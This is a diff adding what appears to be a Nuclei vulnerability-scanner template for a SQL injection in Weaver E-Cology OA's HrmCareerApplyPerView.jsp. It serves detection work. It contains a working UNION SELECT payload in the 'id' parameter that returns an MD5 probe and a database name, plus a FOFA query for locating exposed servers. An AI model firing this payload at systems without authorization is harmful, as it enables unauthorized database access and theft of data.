@@ -1,0 +1,21 @@
+id: ecology-hrmcareerapplyperview-sqli
+info:
+    name: 泛微OA E-Cology HrmCareerApplyPerView.jsp SQL注入漏洞
+    author: xlens
+    severity: high
+    description: |-
+        泛微OA HrmCareerApplyPerView.jsp文件存在SQL注入漏洞，攻击者通过漏洞可以读取服务器敏感文件
+        fofa: app="泛微-协同办公OA"
+    tags: xlens-seed,ecology-hrmcareerapplyperview-sqli,weaver,ecology,sqli
+variables:
+    randstr: '{{rand_base(6)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/pweb/careerapply/HrmCareerApplyPerView.jsp?id=1 union select 1,2,sys.fn_sqlvarbasetostr(HashBytes(''MD5'',''{{randstr}}'')),db_name(1),5,6,7'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - status_code == 200 && contains(body, to_string(md5(randstr)))
